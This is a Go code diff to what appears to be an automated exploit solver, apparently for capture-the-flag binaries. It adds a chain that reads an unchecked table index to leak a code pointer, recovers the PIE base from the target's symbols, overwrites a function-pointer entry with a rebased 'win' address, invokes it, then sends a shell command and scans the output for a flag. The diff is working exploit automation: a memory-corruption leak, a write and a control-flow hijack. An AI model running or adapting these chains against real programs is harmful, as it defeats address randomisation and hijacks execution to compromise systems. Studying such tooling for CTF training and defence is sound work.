@@ -7,6 +7,7 @@ import (
 	"strconv"
 	"strings"
 
+	"github.com/MoriartyPuth/PwnProbes/internal/execution"
 	"github.com/MoriartyPuth/PwnProbes/internal/runner"
 )
 
@@ -62,13 +63,16 @@ func classifyOOBPrompt(text string) oobRole {
 	return oobUnknown
 }
 
-// oobMenu maps the two actions the write->call chain needs.
+// oobMenu maps the actions the index chains need: a set-by-index (write) and a
+// call-by-index (invoke) are required; a read-by-index (disclose a table entry)
+// is optional and is what the leak-driven PIE variant consumes.
 type oobMenu struct {
-	set, call int
+	set, call, read int
 }
 
 // inferOOBMenu reads the menu banner and maps a set-by-index (writes a value into
-// a table entry) and a call-by-index (invokes a table entry) action.
+// a table entry), a call-by-index (invokes a table entry), and — when present — a
+// read-by-index (prints a table entry) action.
 func inferOOBMenu(text string) (oobMenu, bool) {
 	labels := map[int]string{}
 	for _, m := range menuLineRe.FindAllStringSubmatch(text, -1) {
@@ -79,6 +83,7 @@ func inferOOBMenu(text string) (oobMenu, bool) {
 	m := oobMenu{
 		set:  keywordOption(labels, "set", "store", "write", "edit", "register", "update", "modify", "assign", "put", "add", "save"),
 		call: keywordOption(labels, "call", "invoke", "run", "trigger", "exec", "use", "go", "jump", "fire"),
+		read: keywordOption(labels, "show", "print", "read", "view", "get", "display", "dump", "peek", "leak", "inspect"),
 	}
 	return m, m.set >= 0 && m.call >= 0 && m.set != m.call
 }
@@ -153,39 +158,8 @@ func (s *solver) oobWriteThenCall(ctx context.Context, m oobMenu, index int, win
 		value = fmt.Sprintf("%#x", win)
 	}
 
-	// drive sends a menu choice and answers up to a few index/value sub-prompts by
-	// role. wantValue is whether this action writes a value (set) or only an index
-	// (call).
-	drive := func(choice int, wantValue bool) {
-		tr.WriteString(string(conn.RecvUntilIdle(s.idle()))) // prompt/menu before the choice
-		_ = conn.Send([]byte(strconv.Itoa(choice) + "\n"))
-		sentIndex := false
-		for f := 0; f < 4; f++ {
-			p := string(conn.RecvUntilIdle(s.idle()))
-			tr.WriteString(p)
-			switch classifyOOBPrompt(p) {
-			case oobIndex:
-				_ = conn.Send([]byte(strconv.Itoa(index) + "\n"))
-				sentIndex = true
-				if !wantValue {
-					return // call: the index is the only field; invocation follows
-				}
-			case oobValue:
-				_ = conn.Send([]byte(value + "\n"))
-				return // value is the terminal field of a set
-			default:
-				// No further recognizable prompt. If this is a call and we have
-				// already supplied the index, the action is complete.
-				if !wantValue && sentIndex {
-					return
-				}
-				return
-			}
-		}
-	}
-
-	drive(m.set, true)   // table[index] = win
-	drive(m.call, false) // call table[index] == win
+	s.oobAct(conn, &tr, m.set, index, value, true)  // table[index] = win
+	s.oobAct(conn, &tr, m.call, index, "", false)   // call table[index] == win
 	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
 	_ = conn.Send([]byte(driveShell)) // in case win spawns a shell
 	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
@@ -201,4 +175,137 @@ func valueEnc(hexVal bool) string {
 		return "hex"
 	}
 	return "decimal"
+}
+
+// oobAct sends a menu choice and answers up to a few index/value sub-prompts by
+// role. wantValue is whether this action writes a value (set) or only an index
+// (call). Shared by the no-leak and the leak-driven PIE chains.
+func (s *solver) oobAct(conn execution.Session, tr *strings.Builder, choice, index int, value string, wantValue bool) {
+	tr.WriteString(string(conn.RecvUntilIdle(s.idle()))) // prompt/menu before the choice
+	_ = conn.Send([]byte(strconv.Itoa(choice) + "\n"))
+	for f := 0; f < 4; f++ {
+		p := string(conn.RecvUntilIdle(s.idle()))
+		tr.WriteString(p)
+		switch classifyOOBPrompt(p) {
+		case oobIndex:
+			_ = conn.Send([]byte(strconv.Itoa(index) + "\n"))
+			if !wantValue {
+				return // call/read: the index is the only field; output/invocation follows
+			}
+		case oobValue:
+			_ = conn.Send([]byte(value + "\n"))
+			return // value is the terminal field of a set
+		default:
+			return // menu reappeared or no further prompt; action complete
+		}
+	}
+}
+
+// oobReadAt performs a read-by-index action and returns the text the program
+// disclosed (the captured table entry), which the caller fingerprints into a
+// base. It is an index-only action, so it is driven like a call and the disclosed
+// value is the read that follows.
+func (s *solver) oobReadAt(conn execution.Session, tr *strings.Builder, readChoice, index int) string {
+	s.oobAct(conn, tr, readChoice, index, "", false)
+	out := string(conn.RecvUntilIdle(s.idle()))
+	tr.WriteString(out)
+	return out
+}
+
+// chainLeakOOBPieControlStrategy solves the full PIE `last_call` shape without a
+// format string: an index-driven table of function pointers with read, set, and
+// call actions, all unchecked. It reads a table entry to leak a binary code
+// pointer, fingerprints it against the target's own symbols to recover the PIE
+// base (shared with the Tier-1 chains via pieBaseFor), then writes the rebased
+// win address into the entry and calls it — an OOB READ composed into a leak, and
+// an OOB WRITE composed into CONTROL. 64-bit PIE only; it needs the menu's
+// optional read action and at least one win function.
+func (s *solver) chainLeakOOBPieControlStrategy(ctx context.Context) (bool, error) {
+	bin := s.report.Binary
+	if bin.Bits != 64 || bin.Protections["pie"].Status != "enabled" {
+		return false, nil
+	}
+	wins := orderedWinFunctions(bin)
+	if len(wins) == 0 {
+		return false, nil
+	}
+	syms := binarySymbolOffsets(s.path)
+	if len(syms) == 0 {
+		return false, nil
+	}
+
+	conn, cleanup, err := s.open(ctx)
+	if err != nil {
+		return false, err
+	}
+	banner := string(conn.RecvUntilIdle(s.idle()))
+	conn.Close()
+	cleanup()
+	menu, ok := inferOOBMenu(banner)
+	if !ok || menu.read < 0 {
+		s.report.Limitations = append(s.report.Limitations, "no index-driven read/set/call table menu inferred; oob_index_pie_control skipped")
+		return false, nil
+	}
+
+	indices := []int{0, 1, 2, 3, 4, 5, 6, 7, -1, -2, -3}
+	attempts := 0
+	for _, w := range wins {
+		winOff, haveOff := syms[w.name]
+		if !haveOff {
+			continue // need the win function's image offset to rebase it
+		}
+		for _, idx := range indices {
+			for _, hexVal := range []bool{false, true} {
+				if err := ctx.Err(); err != nil {
+					return false, err
+				}
+				if attempts >= maxChainAttempt {
+					s.report.Limitations = append(s.report.Limitations, "oob_index_pie_control: exhausted the attempt budget without a leak+write+call that recovered the flag")
+					return false, nil
+				}
+				attempts++
+				done, err := s.oobPieLeakWriteCall(ctx, menu, idx, winOff, hexVal, syms)
+				if err != nil || done {
+					return done, err
+				}
+			}
+		}
+	}
+	return false, nil
+}
+
+// oobPieLeakWriteCall is one composed attempt: read table[index] to leak a code
+// pointer and establish the PIE base (step 1), write the rebased win into
+// table[index] (step 2, the WRITE), then call index (step 3, CONTROL — the
+// program invokes the rebased win).
+func (s *solver) oobPieLeakWriteCall(ctx context.Context, m oobMenu, index int, winOff uint64, hexVal bool, syms map[string]uint64) (bool, error) {
+	conn, cleanup, err := s.open(ctx)
+	if err != nil {
+		return false, err
+	}
+	defer cleanup()
+	defer conn.Close()
+
+	var tr strings.Builder
+	leakOut := s.oobReadAt(conn, &tr, m.read, index)
+	base, ok := s.pieBaseFor(parseLeaks(leakOut), syms, "oob_index_pie_control") // establishes/reuses PIE base
+	if !ok {
+		return false, nil
+	}
+	win := base + winOff
+	value := strconv.FormatUint(win, 10)
+	if hexVal {
+		value = fmt.Sprintf("%#x", win)
+	}
+
+	s.oobAct(conn, &tr, m.set, index, value, true) // table[index] = rebased win
+	s.oobAct(conn, &tr, m.call, index, "", false)  // call table[index] == win
+	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
+	_ = conn.Send([]byte(driveShell))
+	tr.WriteString(string(conn.RecvUntilIdle(s.idle())))
+
+	out := tr.String()
+	cands := s.ex.Find(out, []byte("oob-pie-marker"), "session")
+	note := fmt.Sprintf("oob pie leak->write->call: read table[%d] -> pie_base=%#x, write %#x (%s), call", index, base, win, valueEnc(hexVal))
+	return s.finalize("oob_index_pie_control", note, []byte(value), runner.Result{Outcome: "session", ExitCode: -1, Stdout: out}, cands), nil
 }
